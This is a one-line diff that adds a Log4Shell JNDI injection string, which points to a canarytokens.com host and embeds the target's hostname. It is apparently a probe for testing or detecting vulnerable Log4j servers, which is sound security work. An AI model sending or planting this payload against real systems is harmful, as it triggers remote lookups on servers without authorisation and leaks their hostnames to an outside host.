@@ -1,0 +1,1 @@
+${jndi:ldap://x${hostName}.L4J.jm8vlefh4qbspkcdmwiqax3zh.canarytokens.com/a}
